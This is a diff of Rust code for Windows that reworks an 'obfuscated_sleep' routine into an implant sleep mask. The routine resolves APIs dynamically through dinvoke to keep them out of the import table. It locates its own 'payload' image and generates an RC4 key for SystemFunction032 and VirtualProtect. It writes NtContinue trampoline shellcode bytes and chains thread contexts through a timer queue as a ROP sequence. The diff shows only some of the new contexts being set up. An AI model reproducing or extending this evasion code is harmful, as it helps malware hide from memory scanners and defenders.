@@ -8,55 +8,79 @@ use windows::Win32::{
     Foundation::{CloseHandle, HANDLE, BOOLEAN, INVALID_HANDLE_VALUE},
     System::{
         Diagnostics::Debug::CONTEXT,
-        Diagnostics::ToolHelp::{
-            CreateToolhelp32Snapshot, Thread32First, Thread32Next, TH32CS_SNAPTHREAD, THREADENTRY32,
-        },
-        LibraryLoader::{GetModuleHandleA, GetProcAddress, LoadLibraryA},
-        Threading::{
-            CreateEventW, CreateTimerQueue, WaitForSingleObject,
-            OpenThread, SuspendThread, ResumeThread, THREAD_SUSPEND_RESUME, 
-            GetCurrentProcessId, GetCurrentThreadId,
-        },
+        Threading::{WaitForSingleObject},
     },
 };
 
-
+#[cfg(windows)]
+#[repr(C)]
+struct USTRING {
+    length: u32,
+    maximum_length: u32,
+    buffer: *mut u8,
+}
 
 #[cfg(windows)]
 pub fn obfuscated_sleep(duration: Duration) {
     let sleep_time_ms = duration.as_millis() as u32;
 
     unsafe {
-        let ntdll = LoadLibraryA(windows::core::s!("ntdll.dll")).unwrap();
-        let advapi32 = LoadLibraryA(windows::core::s!("advapi32.dll")).unwrap();
-        let kernel32 = GetModuleHandleA(windows::core::s!("kernel32.dll")).unwrap();
+        let ntdll_base = dinvoke::get_module_base_address("ntdll.dll");
+        let advapi32_base = dinvoke::get_module_base_address("advapi32.dll");
+        let kernel32_base = dinvoke::get_module_base_address("kernel32.dll");
         
-        let _rtl_capture_context_addr = GetProcAddress(kernel32, windows::core::s!("RtlCaptureContext")).unwrap();
-        let _virtual_protect_addr = GetProcAddress(kernel32, windows::core::s!("VirtualProtect")).unwrap();
-        let set_event_addr = GetProcAddress(kernel32, windows::core::s!("SetEvent")).unwrap();
-        let wait_for_single_object_addr = GetProcAddress(kernel32, windows::core::s!("WaitForSingleObject")).unwrap();
+        let virtual_protect_addr = dinvoke::get_function_address(kernel32_base, "VirtualProtect");
+        let set_event_addr = dinvoke::get_function_address(kernel32_base, "SetEvent");
+        let wait_for_single_object_addr = dinvoke::get_function_address(kernel32_base, "WaitForSingleObject");
         
-        let _system_function_032_addr = GetProcAddress(advapi32, windows::core::s!("SystemFunction032")).unwrap();
-        let nt_continue_addr = GetProcAddress(ntdll, windows::core::s!("NtContinue")).unwrap();
-        let rtl_exit_user_thread_addr = GetProcAddress(ntdll, windows::core::s!("RtlExitUserThread")).unwrap();
+        // advapi32 might need to be loaded first if not present
+        let mut advapi_base_ptr = advapi32_base;
+        if advapi_base_ptr == 0 {
+            let load_lib_addr: unsafe extern "system" fn(*const i8) -> isize = std::mem::transmute(dinvoke::get_function_address(kernel32_base, "LoadLibraryA"));
+            let c_string = std::ffi::CString::new("advapi32.dll").unwrap();
+            advapi_base_ptr = load_lib_addr(c_string.as_ptr()) as usize;
+        }
+
+        let system_function_032_addr = dinvoke::get_function_address(advapi_base_ptr, "SystemFunction032");
+        let nt_continue_addr = dinvoke::get_function_address(ntdll_base, "NtContinue");
+        let rtl_exit_user_thread_addr = dinvoke::get_function_address(ntdll_base, "RtlExitUserThread");
+
+        let create_event_w: unsafe extern "system" fn(*mut c_void, BOOLEAN, BOOLEAN, *const u16) -> HANDLE = std::mem::transmute(dinvoke::get_function_address(kernel32_base, "CreateEventW"));
+        let create_timer_queue: unsafe extern "system" fn() -> HANDLE = std::mem::transmute(dinvoke::get_function_address(kernel32_base, "CreateTimerQueue"));
+        let get_module_handle_a: unsafe extern "system" fn(*const i8) -> HANDLE = std::mem::transmute(dinvoke::get_function_address(kernel32_base, "GetModuleHandleA"));
 
         // Use MANUAL RESET event (true) so ALL threads wake up when signaled
-        let h_event = CreateEventW(None, true, false, None).unwrap();
-        let h_timer_queue = CreateTimerQueue().unwrap();
+        let h_event = create_event_w(std::ptr::null_mut(), BOOLEAN(1), BOOLEAN(0), std::ptr::null());
+        let h_timer_queue = create_timer_queue();
+
+        // Get payload base and size
+        let base = get_module_handle_a(std::ptr::null()).0 as *mut u8;
+        let e_lfanew = *(base.add(0x3C) as *const u32);
+        let nt_headers = base.add(e_lfanew as usize);
+        let size_of_image = *(nt_headers.add(0x50) as *const u32);
+        // Make sure size_of_image is page aligned
+        let size_of_image = (size_of_image + 0xFFF) & !0xFFF;
 
         // We need an event to wait on
         // ---------------------------------------------------------
         // Build the ROP Chains in the Context Structures
         struct ObfVars {
-            contexts: [CONTEXT; 3],
+            contexts: [CONTEXT; 7],
             sleep_time_ms: u32,
             h_event: HANDLE,
             wait_for_single_object_addr: u64,
             set_event_addr: u64,
             rtl_exit_user_thread_addr: u64,
             nt_continue_addr: u64,
+            virtual_protect_addr: u64,
+            system_function_032_addr: u64,
             trampoline_base: u64,
             restored: bool,
+            base_addr: u64,
+            size_of_image: u32,
+            rc4_key: [u8; 16],
+            data_str: USTRING,
+            key_str: USTRING,
         }
         
         let layout = std::alloc::Layout::new::<ObfVars>();
@@ -69,6 +93,25 @@ pub fn obfuscated_sleep(duration: Duration) {
         obf_vars.set_event_addr = set_event_addr as u64;
         obf_vars.rtl_exit_user_thread_addr = rtl_exit_user_thread_addr as u64;
         obf_vars.nt_continue_addr = nt_continue_addr as u64;
+        obf_vars.virtual_protect_addr = virtual_protect_addr as u64;
+        obf_vars.system_function_032_addr = system_function_032_addr as u64;
+        obf_vars.base_addr = base as u64;
+        obf_vars.size_of_image = size_of_image;
+
+        let tsc = core::arch::x86_64::_rdtsc();
+        let tsc_bytes = tsc.to_le_bytes();
+        for i in 0..8 {
+            obf_vars.rc4_key[i] = tsc_bytes[i];
+            obf_vars.rc4_key[i+8] = tsc_bytes[i].wrapping_add(0x5A);
+        }
+
+        obf_vars.data_str.length = size_of_image;
+        obf_vars.data_str.maximum_length = size_of_image;
+        obf_vars.data_str.buffer = base;
+
+        obf_vars.key_str.length = 16;
+        obf_vars.key_str.maximum_length = 16;
+        obf_vars.key_str.buffer = obf_vars.rc4_key.as_mut_ptr();
 
         let shellcode_addr = windows::Win32::System::Memory::VirtualAlloc(
             None,
@@ -79,22 +122,15 @@ pub fn obfuscated_sleep(duration: Duration) {
 
         obf_vars.trampoline_base = shellcode_addr as u64;
 
-        // Build 2 trampolines to perfectly sequence the ROP chain
+        // Build 2 trampolines
         let mut shellcode: Vec<u8> = vec![];
         for i in 1..=2 {
-            // mov rcx, &contexts[i]
             shellcode.extend_from_slice(&[0x48, 0xB9]);
             let context_ptr = &mut obf_vars.contexts[i] as *mut _ as u64;
             shellcode.extend_from_slice(&context_ptr.to_le_bytes());
-
-            // mov rdx, 0 (TestAlert = FALSE)
-            shellcode.extend_from_slice(&[0x48, 0x31, 0xD2, 0x90, 0x90, 0x90, 0x90]); // 7 bytes to match previous length
-
-            // mov rax, nt_continue_addr
+            shellcode.extend_from_slice(&[0x48, 0x31, 0xD2, 0x90, 0x90, 0x90, 0x90]); // mov rdx, 0
             shellcode.extend_from_slice(&[0x48, 0xB8]);
             shellcode.extend_from_slice(&(nt_continue_addr as u64).to_le_bytes());
-
-            // jmp rax
             shellcode.extend_from_slice(&[0xFF, 0xE0]);
         }
 
@@ -104,7 +140,6 @@ pub fn obfuscated_sleep(duration: Duration) {
             unsafe {
             let obf_vars = &mut *(param as *mut ObfVars);
 
-            // Capture the context of the current thread
             let rtl_capture_context: unsafe extern "system" fn(*mut CONTEXT) = std::mem::transmute(
                 windows::Win32::System::LibraryLoader::GetProcAddress(
                     windows::Win32::System::LibraryLoader::GetModuleHandleA(windows::core::s!("ntdll.dll")).unwrap(),
@@ -121,34 +156,28 @@ pub fn obfuscated_sleep(duration: Duration) {
             }
             obf_vars.restored = true;
             
-            obf_vars.contexts[0] = original_context;
-            obf_vars.contexts[0].ContextFlags = windows::Win32::System::Diagnostics::Debug::CONTEXT_FLAGS(0x10000b);
+            for i in 0..3 {
+                obf_vars.contexts[i] = original_context;
+                obf_vars.contexts[i].ContextFlags = windows::Win32::System::Diagnostics::Debug::CONTEXT_FLAGS(0x10000b);
 
-            let base_rsp = obf_vars.contexts[0].Rsp;
-            let trampoline_base = obf_vars.trampoline_base;
+                let base_rsp = obf_vars.contexts[i].Rsp;
+                let trampoline_base = obf_vars.trampoline_base;
+
+                let mut safe_rsp = base_rsp - 0x1000 - (i as u64 * 0x200); 
+                safe_rsp &= !0xF;
+                let caller_rsp = safe_rsp - 0x20;
+                let final_rsp = caller_rsp - 0x8;
+                obf_vars.contexts[i].Rsp = final_rsp;
+                
+                *(obf_vars.contexts[i].Rsp as *mut u64) = trampoline_base + (i as u64 * 29);
+            }
 
             // Context 0: WaitForSingleObject (Sleep)
-            let mut safe_rsp = base_rsp - 0x1000; // Increase stack gap to prevent overlapping with timer thread
-            safe_rsp &= !0xF; // 16-byte align
-            let caller_rsp = safe_rsp - 0x20; // 32 bytes shadow space
-            let final_rsp = caller_rsp - 0x8; // Simulate CALL pushing return address
-            
-            obf_vars.contexts[0].Rsp = final_rsp;
-            *(obf_vars.contexts[0].Rsp as *mut u64) = trampoline_base; // Returns to Trampoline 1
-            
             obf_vars.contexts[0].Rip = obf_vars.wait_for_single_object_addr;
-            obf_vars.contexts[0].Rcx = 0xFFFFFFFFFFFFFFFF; // GetCurrentProcess()
+            obf_vars.contexts[0].Rcx = 0xFFFFFFFFFFFFFFFF;
             obf_vars.contexts[0].Rdx = obf_vars.sleep_time_ms as u64;
 
             // Context 1: SetEvent
-            obf_vars.contexts[1] = obf_vars.contexts[0];
-            let mut safe_rsp = base_rsp - 0x1200;
-            safe_rsp &= !0xF;
-            let caller_rsp = safe_rsp - 0x20;
-            let final_rsp = caller_rsp - 0x8;
-            obf_vars.contexts[1].Rsp = final_rsp;
-            *(obf_vars.contexts[1].Rsp as *mut u64) = trampoline_base + 29; // Returns to Trampoline 2
-            
             obf_vars.contexts[1].Rip = obf_vars.set_event_addr;
             obf_vars.contexts[1].Rcx = obf_vars.h_event.0 as u64;
 
@@ -176,9 +205,6 @@ pub fn obfuscated_sleep(duration: Duration) {
         
         WaitForSingleObject(h_event, windows::Win32::System::Threading::INFINITE);
         
-        // Use INVALID_HANDLE_VALUE (-1) to WAIT for the worker thread to finish completely!
-        // This eliminates the race condition where DeleteTimerQueueEx was returning immediately
-        // while the worker thread was still restoring its context.
         let _ = windows::Win32::System::Threading::DeleteTimerQueueEx(h_timer_queue, INVALID_HANDLE_VALUE);
         let _ = CloseHandle(h_event);
         
